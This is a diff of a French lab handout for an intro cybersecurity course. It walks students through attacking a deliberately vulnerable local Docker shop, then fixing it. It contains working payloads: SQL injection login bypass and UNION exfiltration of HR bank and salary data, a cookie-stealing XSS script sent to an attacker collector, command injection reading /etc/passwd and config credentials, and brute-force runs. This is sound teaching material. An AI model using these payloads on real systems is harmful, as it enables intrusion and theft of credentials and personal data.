@@ -8,54 +8,30 @@
 
 ---
 
-# 📥 À faire avant la séance
+## Démarrer le lab
 
-Ces étapes demandent Internet et prennent du temps : faites-les **chez vous, avant la séance**.
-
-### 1. Installer Docker
-
-**Docker Desktop** (Windows, macOS) : https://www.docker.com/products/docker-desktop/ . Sous Linux : Docker Engine et le plugin `docker compose`. Aucun autre outil n'est nécessaire (les scripts d'attaque tournent dans un conteneur).
-
-### 2. Télécharger le dossier du lab
-
-Le lab se trouve dans le dépôt du cours, https://github.com/nasri-lab/introduction-cybersecurity , dans le dossier `labs` :
-- le dossier **`lab9`** : tous les fichiers du lab, prêts à l'emploi ;
-- le fichier **`lab9.md`** : cet énoncé.
-
-1. Téléchargez le dépôt (bouton **Code › Download ZIP**, ou `git clone`) :
-   ```powershell
-   git clone https://github.com/nasri-lab/introduction-cybersecurity.git
-   ```
-2. Ouvrez un terminal **dans le dossier `lab9`** :
-   ```powershell
-   cd introduction-cybersecurity/labs/lab9
-   ```
-   Avec le ZIP, le dossier s'appelle `introduction-cybersecurity-main/labs/lab9`.
-
-> Les commandes sont écrites pour **PowerShell** ; elles fonctionnent telles quelles sous Linux et macOS, sauf quand une variante bash est indiquée.
-
-### 3. Démarrer et vérifier
-
+Dans un terminal, placez-vous dans le dossier **`lab9`**, puis :
 ```powershell
 docker compose up -d --build
 docker compose ps
 ```
 → **`injlab-db`, `injlab-web`, `injlab-attaquant` à l'état `running`.**
 
-Attendez ~20 s que MySQL finisse son initialisation (la première fois) :
+La première fois, attendez ~20 s que MySQL finisse son initialisation :
 ```powershell
 docker compose logs db | findstr "ready for connections"   # PowerShell
 docker compose logs db | grep "ready for connections"      # bash
 ```
 
-| Adresse | Rôle |
-|---|---|
-| http://localhost:8080 | La boutique **ShopLab** (la cible) |
-| http://localhost:8081/cookies.php | Cookies récoltés par l'attaquant |
-| `ssh -p 2222 <user>@localhost` | Service SSH de la cible |
+Le lab met en scène **trois machines** : la cible (la boutique + son SSH), la base de données, et le poste de l'attaquant. Vous y accédez par ces adresses :
 
-Comptes applicatifs (pour référence) : `admin`, `alice`, `bob`, `carla`, `david`.
-Vous ne connaissez **pas** leurs mots de passe : c'est tout l'intérêt.
+| Adresse | À quoi elle sert |
+|---|---|
+| http://localhost:8080 | **La cible** : la boutique *ShopLab* que vous allez attaquer. Vous arrivez sur sa page de connexion. |
+| http://localhost:8081/cookies.php | **Côté attaquant** : la page où atterrissent les cookies volés par l'XSS (étape 4). |
+| `ssh -p 2222 <user>@localhost` | **Le service SSH de la cible** : la porte attaquée par le brute force (étape 6). |
+
+L'application est **unique** : tout commence par la **connexion**, et les fonctionnalités (recherche, livre d'or, diagnostic, admin) sont **à l'intérieur**, accessibles une fois authentifié. Vous ne connaissez aucun mot de passe : votre premier travail est justement d'entrer.
 
 ---
 
@@ -67,7 +43,7 @@ Vous jouez l'attaquant. Reproduisez chaque étape et **notez ce que vous obtenez
 
 ### 1. Contourner le formulaire de connexion (injection SQL)
 
-Rendez-vous sur **Connexion** (`/login.php`). La requête d'authentification concatène votre saisie :
+Sur http://localhost:8080, vous êtes devant le formulaire de **connexion**. En interne, il exécute :
 ```sql
 SELECT username, role FROM utilisateurs
 WHERE username = '<saisie>' AND password = '<md5(saisie)>'
@@ -79,7 +55,7 @@ Dans le champ **Nom d'utilisateur**, saisissez (mot de passe laissé **vide**) :
 ```
 > ⚠️ Gardez l'**espace** après `--` (commentaire MySQL).
 
-→ **Vous êtes connecté en `admin`.** Le lien **Admin** apparaît ; ouvrez `/admin.php`.
+→ **Vous êtes authentifié en `admin`** et **redirigé vers l'espace membre**, avec accès à toutes les fonctionnalités, dont la **console d'administration**.
 
 **Questions.** Pourquoi `' OR '1'='1' -- ` renvoie-t-il une ligne ? Testez `admin' -- ` : que se passe-t-il ? Notez l'erreur SQL affichée quand vous saisissez juste `'`.
 
@@ -87,7 +63,7 @@ Dans le champ **Nom d'utilisateur**, saisissez (mot de passe laissé **vide**) :
 
 ### 2. Recherche → UNION et exfiltration d'une autre base
 
-Rendez-vous sur **Recherche** (`/recherche.php`). La requête est :
+Ouvrez **Recherche**. La zone de saisie occupe toute la largeur, et **la requête SQL réellement exécutée s'affiche sous le formulaire** : utilisez-la pour construire vos injections pas à pas. La requête de base est :
 ```sql
 SELECT nom, description FROM produits WHERE nom LIKE '%<saisie>%'
 ```
@@ -111,7 +87,14 @@ zzz' UNION SELECT schema_name, '' FROM information_schema.schemata --
 ```
 → Vous voyez notamment la base **`rh`**.
 
-**d) Exfiltrer la base RH** (autre base, car le compte SQL est sur-privilégié)
+**d) Découvrir les tables et leurs colonnes** (reconnaissance de la base `rh`)
+```
+zzz' UNION SELECT table_name, '' FROM information_schema.tables WHERE table_schema='rh' -- 
+zzz' UNION SELECT column_name, data_type FROM information_schema.columns WHERE table_schema='rh' AND table_name='employes' -- 
+```
+→ Vous apprenez que `rh.employes` contient `nom`, `poste`, `cin`, `rib`, `salaire`. **Vous savez maintenant quoi voler.**
+
+**e) Exfiltrer la base RH** (autre base, car le compte SQL est sur-privilégié)
 ```
 zzz' UNION SELECT nom, rib FROM rh.employes -- 
 zzz' UNION SELECT nom, CONCAT(cin,' | ',salaire) FROM rh.employes -- 
@@ -136,35 +119,42 @@ Les mots de passe sont stockés en **MD5 non salé**. Récupérez les hash de l'
 
 ### 4. XSS stockée et vol de session
 
-Rendez-vous sur **Livre d'or** (`/commentaires.php`). Les messages sont affichés **tels quels**. Publiez :
+Ouvrez **Livre d'or** : les messages sont affichés tels quels. Publiez ce message :
 ```html
 <script>new Image().src='http://localhost:8081/collect.php?c='+encodeURIComponent(document.cookie)</script>
 ```
 
-Le cookie de session **n'est pas `HttpOnly`** : il part chez l'attaquant à chaque visite du livre d'or.
+Le script s'exécute dans le navigateur de **chaque** visiteur du livre d'or.
 
-**Simuler la victime admin.** Dans un autre navigateur (ou en navigation privée) : connectez-vous en `admin` (étape 1) puis ouvrez le livre d'or.
+**Simuler la victime admin.** Dans un **autre navigateur** (ou une fenêtre privée) : connectez-vous en `admin` (étape 1), puis ouvrez le livre d'or.
 
-**Côté attaquant.** Ouvrez http://localhost:8081/cookies.php → **vous voyez le `PHPSESSID` de l'admin.**
+**Côté attaquant.** Ouvrez http://localhost:8081/cookies.php → **vous récupérez le `PHPSESSID` de l'admin.**
 
-**Rejeu de la session**, sans mot de passe :
-```bash
-curl -b "PHPSESSID=<valeur volée>" http://localhost:8080/admin.php
-```
-→ **La console admin répond** : la session est détournée.
+**Rejeu de la session, dans le navigateur (sans mot de passe).** Dans le navigateur de l'attaquant (celui qui n'est **pas** connecté) :
+1. Allez sur http://localhost:8080 (vous êtes sur la page de connexion).
+2. Ouvrez les outils de développement (**F12**).
+   - **Chrome** : onglet *Application* › *Cookies* › `http://localhost:8080`.
+   - **Firefox** : onglet *Stockage* › *Cookies* › `http://localhost:8080`.
+3. Remplacez la valeur du cookie **`PHPSESSID`** par celle qui a été volée (créez le cookie s'il n'existe pas).
+4. Naviguez vers http://localhost:8080/admin.php.
 
-**Questions.** Qu'est-ce qui a rendu le cookie lisible par JavaScript ? Que change `HttpOnly` ?
+→ **Vous êtes admin, sans avoir saisi de mot de passe** : la session est détournée.
+
+**Questions.** Pourquoi ce cookie a-t-il pu être lu par le JavaScript de l'étape ? (Indice : regardez l'attribut `HttpOnly` du cookie dans les outils de développement.) Que changerait sa présence ?
 
 ---
 
-### 5. Injection de commande et lecture de /etc/passwd
+### 5. Injection de commande
 
-Rendez-vous sur **Diagnostic** (`/diag.php`). L'outil exécute `ping -c 1 <cible>`. Saisissez :
+Ouvrez **Diagnostic** : l'outil exécute `ping -c 1 <cible>`. Testez d'abord un enchaînement de commande, puis la lecture de fichiers sensibles :
 ```
 127.0.0.1 ; id
+127.0.0.1 ; cat /var/www/html/config.php
 127.0.0.1 ; cat /etc/passwd
 ```
-→ **La sortie de `id` puis `/etc/passwd`** s'affichent : vous listez les utilisateurs système (`alice`, `bob`, `carla`, `david`, `webadmin`, `backup`…). Copiez la sortie `/etc/passwd` pour l'étape suivante.
+→ `id` confirme l'exécution ; **`config.php` révèle les identifiants de connexion à la base** (`webapp` / `webapp123`) ; **`/etc/passwd` liste les utilisateurs système** (`alice`, `bob`, `carla`, `david`, `webadmin`, `backup`…).
+
+**Conserver le `/etc/passwd` pour l'étape suivante.** Copiez la sortie de `cat /etc/passwd` depuis la page et collez-la dans un fichier nommé **`etc-passwd.txt`**, enregistré **dans le dossier `lab9`** (à côté de `docker-compose.yml`).
 
 **Question.** Quelle partie de la saisie a permis d'enchaîner une 2ᵉ commande ?
 
@@ -172,12 +162,14 @@ Rendez-vous sur **Diagnostic** (`/diag.php`). L'outil exécute `ping -c 1 <cible
 
 ### 6. Brute force SSH avec les comptes trouvés (script Python)
 
-`brute_ssh.py` lit les comptes du `/etc/passwd` récupéré et teste un dictionnaire sur le SSH de la cible :
+Le script `brute_ssh.py` lit les comptes du `/etc/passwd` récupéré et teste le dictionnaire `dictionnaire.txt` sur le SSH de la cible.
+
+> ⚠️ Ne pas confondre : **`dictionnaire.txt`** = les mots de passe à *essayer* ; **`etc-passwd.txt`** = les *utilisateurs* de la cible.
+
+Transférez votre `etc-passwd.txt` dans le conteneur attaquant, puis lancez :
 ```powershell
-# copier le /etc/passwd récupéré dans le conteneur attaquant
-docker compose cp passwd.txt attaquant:/tmp/passwd.txt
-# lancer l'attaque (cible interne : web:22)
-docker compose exec attaquant python3 /scripts/brute_ssh.py /tmp/passwd.txt
+docker compose cp etc-passwd.txt attaquant:/tmp/etc-passwd.txt
+docker compose exec attaquant python3 /scripts/brute_ssh.py /tmp/etc-passwd.txt
 ```
 → **Plusieurs comptes tombent** (`alice:soleil`, `bob:azerty`, …). Le compte `backup` **résiste** (mot de passe fort).
 
@@ -187,7 +179,7 @@ docker compose exec attaquant python3 /scripts/brute_ssh.py /tmp/passwd.txt
 
 ### 7. Brute force du formulaire de connexion
 
-Le formulaire n'a **aucune** limite de tentatives :
+Le formulaire n'a **aucune** limite de tentatives. `brute_login.py` teste le même dictionnaire sur la page de connexion :
 ```powershell
 docker compose exec attaquant python3 /scripts/brute_login.py --user alice
 ```
@@ -214,7 +206,7 @@ docker compose cp web/app-fix/inc.php       web:/var/www/html/inc.php
 docker compose cp web/app-fix/login.php     web:/var/www/html/login.php
 docker compose cp web/app-fix/recherche.php web:/var/www/html/recherche.php
 ```
-Rejouez `' OR '1'='1' -- ` et les payloads UNION → **plus de contournement, plus d'exfiltration.**
+Rejouez `' OR '1'='1' -- ` et les payloads UNION → **plus de contournement, plus d'exfiltration.** (La recherche affiche désormais la requête **préparée** : la saisie est un paramètre, pas du code.)
 
 > **Bilan du fix : injection SQL**
 > - **Problème :** la saisie était concaténée dans la requête.
@@ -227,7 +219,7 @@ Rejouez `' OR '1'='1' -- ` et les payloads UNION → **plus de contournement, pl
 ```powershell
 docker compose exec -T db mysql -uroot -prootpass < web/app-fix/fix-droits.sql
 ```
-Rejouez `zzz' UNION SELECT nom, rib FROM rh.employes -- ` → **« access denied » sur `rh`** : même injectée, il n'y a plus rien à voler côté RH.
+Rejouez `zzz' UNION SELECT nom, rib FROM rh.employes -- ` (sur la version non encore corrigée de la recherche) → **« access denied » sur `rh`** : même injectée, il n'y a plus rien à voler côté RH.
 
 > **Bilan du fix : moindre privilège**
 > - **Problème :** une faille sur l'appli donnait accès à **toutes** les bases.
@@ -250,11 +242,11 @@ docker compose exec -T db mysql -uroot -prootpass app < web/app-fix/fix-motdepas
 ---
 
 ### Fix 4 — XSS & vol de session
-`inc.php` (déjà déployé) pose le cookie `HttpOnly` + `SameSite` + un en-tête **CSP** ; déployez aussi :
+`inc.php` (déjà déployé) pose le cookie **`HttpOnly`** + `SameSite` + un en-tête **CSP** ; déployez aussi :
 ```powershell
 docker compose cp web/app-fix/commentaires.php web:/var/www/html/commentaires.php
 ```
-Republiez le payload `<script>…</script>` → **le script s'affiche comme du texte** et ne peut plus lire le cookie.
+Republiez le payload `<script>…</script>` → **le script s'affiche comme du texte** ; et dans les outils de développement, le cookie `PHPSESSID` est maintenant marqué `HttpOnly` : `document.cookie` ne le voit plus, le vol échoue.
 
 > **Bilan du fix : XSS**
 > - **Problème :** message affiché tel quel + cookie lisible en JS.
@@ -267,7 +259,7 @@ Republiez le payload `<script>…</script>` → **le script s'affiche comme du t
 ```powershell
 docker compose cp web/app-fix/diag.php web:/var/www/html/diag.php
 ```
-Rejouez `127.0.0.1 ; cat /etc/passwd` → **« Cible invalide »** : l'entrée est validée (IP/nom d'hôte) et l'argument échappé.
+Rejouez `127.0.0.1 ; cat /etc/passwd` → **« Cible invalide »** : l'entrée est validée (IP/nom d'hôte) et l'argument échappé — impossible d'enchaîner une commande ni de lire `config.php`.
 
 > **Bilan du fix : injection de commande**
 > - **Problème :** la saisie partait telle quelle au shell.
@@ -293,7 +285,7 @@ docker compose exec attaquant python3 /scripts/brute_login.py --user alice
 
 ## À rendre
 
-1. Pour chaque attaque de l'exercice 1 : le payload et une **capture d'écran** du résultat (login admin, données RH, cookie volé, `/etc/passwd`, comptes SSH cassés).
+1. Pour chaque attaque de l'exercice 1 : le payload et une **capture d'écran** du résultat (login admin, colonnes/données RH, cookie volé et rejeu, `config.php`, `/etc/passwd`, comptes SSH cassés).
 2. Les hash MD5 récupérés et les mots de passe retrouvés.
 3. La preuve, pour chaque fix, que l'attaque **échoue** après correction.
 4. Pour chaque correction, **en vos propres mots** : où était le problème, pourquoi, et quelle est la solution.
@@ -317,12 +309,13 @@ lab9/
 │   ├── Dockerfile
 │   ├── entrypoint.sh
 │   ├── app/            (version vulnérable — exercice 1)
-│   │   ├── inc.php  index.php  login.php  logout.php  admin.php
-│   │   ├── recherche.php  commentaires.php  diag.php  style.css
+│   │   ├── config.php  inc.php  index.php  login.php  logout.php
+│   │   ├── accueil.php  admin.php  recherche.php  commentaires.php
+│   │   ├── diag.php  style.css
 │   └── app-fix/        (version corrigée — exercice 2)
 │       ├── inc.php  login.php  recherche.php  commentaires.php  diag.php
 │       ├── fix-droits.sql  fix-motdepasse.sql
 └── attaquant/
     ├── Dockerfile  collect.php  cookies.php
-    ├── brute_ssh.py  brute_login.py  passwords.txt
+    ├── brute_ssh.py  brute_login.py  dictionnaire.txt
 ```
